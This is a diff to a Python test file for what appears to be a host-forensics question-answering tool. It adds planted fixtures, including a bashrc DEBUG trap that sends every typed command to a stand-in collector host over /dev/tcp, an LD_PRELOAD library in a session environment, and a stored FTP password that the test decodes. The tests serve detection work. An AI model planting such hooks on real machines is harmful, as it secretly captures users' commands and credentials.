@@ -1942,8 +1942,6 @@ eq("USB serial from an old kernel log on a date", ("s_kernel_usb_serial", ["5B7D
     "Late on 9 March a USB stick was attached; a rotated kernel log kept the event. What serial number did the stick give? ( EXAMPLE: 00AA11BB22CC )"))
 fa.named_homes, fa.home_dirs, fa.logs, fa.all_logs, fa.journal, fa.is_pkg_path = real_named, real_homes, real_logs, real_all_logs, real_j, real_pkg
 
-print("ok" if not fails else f"{fails} failure(s)")
-sys.exit(1 if fails else 0)
 
 # ---------- a service's extra listen port from its unit override ----------
 d = tempfile.mkdtemp()
@@ -1957,4 +1955,101 @@ q = "The gatekeeper daemon now also waits for clients on another port. Give that
 eq("unit extra port: only the named service's override, the stock port left out", ("s_unit_extra_port", ["6021"]), solve(q))
 eq("unit extra port: nothing when the override only repeats the stock port", [], fa.s_unit_extra_port("An unknown widget listens on one more port?")[0])
 fa.UNIT_DIRS, fa.ETC_UNITS = real_ud, real_eu
+# --- "<program> in <user>'s account": values from that program's own files in the home
+real_named = fa.named_homes
+H = d + "/apph/tamar"
+os.makedirs(H + "/.config/deluge"); os.makedirs(H + "/.gramps"); os.makedirs(H + "/.config/rclone"); os.makedirs(H + "/.gftp")
+open(H + "/.msmtprc", "w").write("account clinic\nhost mail.clinic.lan\nport 25\n\naccount relay\nhost smtp.relaybox-qa.example\nport 2525\n")
+open(H + "/.config/deluge/execute.conf", "w").write('{"commands": [["1", "complete", "/home/tamar/.bin/qa-after-done"]], "download_location": "/home/tamar/Downloads"}\n')
+open(H + "/.gramps/recent-files.xml", "w").write('<item filename="/home/tamar/trees/local.gramps"/>\n<item filename="/media/tamar/STICK7/kin-archive.gramps" last="1"/>\n')
+open(H + "/.config/rclone/rclone.conf", "w").write("[vault]\ntype = s3\nendpoint = objects.qa-coldstore.example\nhost_bucket = %(bucket)s.objects.qa-coldstore.example\n")
+open(H + "/.gftp/bookmarks", "w").write("[archive]\nhostname=ftp.qa-outsidevault.example\npassword=*encoded*" +
+                                         base64.b64encode(b"Quill-Ink-47").decode() + "\n[intranet]\nhostname=10.9.9.9\n")
+fa.named_homes = lambda q: [H] if "tamar" in q else []
+eq("app: relay host outside", ("s_app_account_value", ["smtp.relaybox-qa.example"]), solve(
+    "msmtp in tamar's account can also hand mail to a relay that the clinic does not run. Name that relay host."))
+eq("app: program run when a job completes", ("s_app_account_value", ["/home/tamar/.bin/qa-after-done"]), solve(
+    "Deluge in tamar's account starts a helper program once a transfer completes. Give its full path."))
+eq("app: file opened from a USB stick", ("s_app_account_value", ["kin-archive.gramps"]), solve(
+    "Gramps in tamar's account most recently worked on a family tree kept on a USB stick. What is that file called?"))
+eq("app: %(bucket)s host is the endpoint itself", ("s_app_account_value", ["objects.qa-coldstore.example"]), solve(
+    "rclone in tamar's account copies archives into cold storage the clinic does not own. Which host?"))
+eq("app: encoded password decoded", ("s_app_account_value", ["Quill-Ink-47"]), solve(
+    "gFTP in tamar's account remembers a login for a site off the clinic network. What password does it hold?"))
+fa.named_homes = real_named
+
+# --- LD_PRELOAD in a home's session environment
+os.makedirs(d + "/preh/ruth", exist_ok=True)
+open(d + "/preh/ruth/.pam_environment", "w").write("TZ DEFAULT=UTC\nLD_PRELOAD DEFAULT=/home/ruth/.cache/libqahook.so\n")
+fa.named_homes = lambda q: [d + "/preh/ruth"] if "ruth" in q else []
+eq("home preload library", ("s_home_preload", ["/home/ruth/.cache/libqahook.so"]), solve(
+    "Something ruth set up preloads an additional library into each program of her desktop session; which one?"))
+fa.named_homes = real_named
+
+# --- Snapcast stream sources
+open(d + "/snapqa.conf", "w").write("[stream]\nsource = pipe:///tmp/fifo?name=main\nsource = process:///opt/qa/beeper?name=b\n"
+                                    "source = tcp://0.0.0.0:6123?name=open&mode=server\nsource = tcp://10.0.0.4:7000?name=up&mode=client\n")
+redirect("/etc/snapserver.conf", d + "/snapqa.conf")
+eq("snapcast stream program", ("s_snap_stream", ["/opt/qa/beeper"]), solve("Which program does a snapcast stream start instead of reading audio?"))
+eq("snapcast open tcp stream port", ("s_snap_stream", ["6123"]), solve("A snapserver stream listens for any sender; give that stream's port."))
+restore()
+
+# --- SANE backends from no package, net.conf hosts
+real_pkg2, real_sane = fa.is_pkg_path, fa.SANE_DIR
+fa.SANE_DIR = d + "/saneqa"; os.makedirs(fa.SANE_DIR + "/dll.d")
+open(fa.SANE_DIR + "/dll.d/hplip", "w").write("hpaio\n"); open(fa.SANE_DIR + "/dll.d/qaextra", "w").write("# added\nqaphantom\n")
+open(fa.SANE_DIR + "/net.conf", "w").write("connect_timeout = 30\nlocalhost\nscan2.office.lan\nscanners.qa-remote.example\n")
+fa.is_pkg_path = lambda p: p.endswith("/hplip")
+eq("SANE backend from no package", ("s_sane_backend", ["qaphantom"]), solve("Which SANE backend was added without any package?"))
+eq("SANE net host outside", ("s_sane_net_host", ["scanners.qa-remote.example"]), solve(
+    "SANE has been set to search for scanners on a host outside the office as well. Name the machine."))
+fa.is_pkg_path, fa.SANE_DIR = real_pkg2, real_sane
+
+# --- a shell hook that ships each typed command off the machine
+real_hooks = fa.SHELL_HOOK_FILES
+open(d + "/qa-bashrc", "w").write("export PROMPT_COMMAND='history -a'\ntrap 'echo \"$BASH_COMMAND\" >/dev/tcp/cmds.qa-collect.example/514' DEBUG\n")
+fa.SHELL_HOOK_FILES = [d + "/qa-bashrc"]
+real_glob_h = fa.glob.glob
+fa.glob.glob = lambda pat, *a, **k: [] if pat.startswith(("/etc/profile.d", "/etc/environment.d")) else real_glob_h(pat, *a, **k)
+eq("shell hook host", ("s_shell_hook_host", ["cmds.qa-collect.example"]), solve(
+    "Each interactive shell on this host forwards every command entered to a remote collector. Which host?"))
+fa.glob.glob = real_glob_h; fa.SHELL_HOOK_FILES = real_hooks
+
+# --- munin-node plugin from no package, and the program it starts
+real_mp, real_pkg3 = fa.MUNIN_PLUGIN_DIR, fa.is_pkg_path
+fa.MUNIN_PLUGIN_DIR = d + "/muninqa"; os.makedirs(fa.MUNIN_PLUGIN_DIR); os.makedirs(d + "/munstock")
+open(d + "/munstock/cpu", "w").write("#!/bin/sh\n/usr/bin/awk '{print}' /proc/stat\n")
+os.symlink(d + "/munstock/cpu", fa.MUNIN_PLUGIN_DIR + "/cpu")
+open(fa.MUNIN_PLUGIN_DIR + "/qa_temps", "w").write("#!/bin/sh\n# graph\n/usr/bin/printf 'temp.value 1\\n'\n/srv/qa/tools/pull-temps \"$1\"\n")
+fa.is_pkg_path = lambda p: "munstock" in p
+real_rp = fa.os.path.realpath
+fa.os.path.realpath = lambda p: "/usr/share/munin/plugins/cpu" if p.endswith("/cpu") else real_rp(p)
+eq("munin plugin program", ("s_munin_plugin_prog", ["/srv/qa/tools/pull-temps"]), solve(
+    "A munin plugin that munin never shipped runs an extra program. Which program?"))
+fa.os.path.realpath, fa.MUNIN_PLUGIN_DIR, fa.is_pkg_path = real_rp, real_mp, real_pkg3
+
+# --- sudo secure_path with one more folder
+os.makedirs(d + "/sudoqa/sudoers.d")
+open(d + "/sudoqa/sudoers", "w").write('Defaults secure_path="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"\n')
+open(d + "/sudoqa/sudoers.d/40-qa", "w").write('Defaults secure_path="/opt/qa-tools/bin:/usr/sbin:/usr/bin:/sbin:/bin"\n')
+redirect("/etc/sudoers", d + "/sudoqa/sudoers")
+eq("sudo secure_path extra folder", ("s_sudo_secure_path", ["/opt/qa-tools/bin"]), solve(
+    "When run through sudo, where else does sudo look for programs? Give the folder."))
+restore()
+
+# --- a previous, compressed log: the address outside, not the known private one
+os.makedirs(d + "/rotq")
+with gzip.open(d + "/rotq/qa-node.log.1.gz", "wt") as g:
+    g.write('2027/01/03-23:50:01 CONNECT TCP Peer: "[::ffff:10.20.0.5]:40112" Local: "[::ffff:10.20.0.9]:4949"\n'
+            '2027/01/04-00:10:01 CONNECT TCP Peer: "[::ffff:10.20.0.5]:40188" Local: "[::ffff:10.20.0.9]:4949"\n'
+            '2027/01/04-02:40:44 CONNECT TCP Peer: "[::ffff:203.0.113.77]:51340" Local: "[::ffff:10.20.0.9]:4949"\n')
+real_fu = fa.files_under
+fa.files_under = lambda dirs, limit=4000: real_fu([d + "/rotq"]) if dirs == ["/var/log"] else real_fu(dirs, limit)
+eq("older compressed log, the outside address", ("s_rotated_log_ip", ["203.0.113.77"]), solve(
+    "An older, compressed log of the node shows connections overnight from somewhere outside the site network. Which IP?"))
+fa.files_under = real_fu
+
 shutil.rmtree(d)
+
+print("ok" if not fails else f"{fails} failure(s)")
+sys.exit(1 if fails else 0)
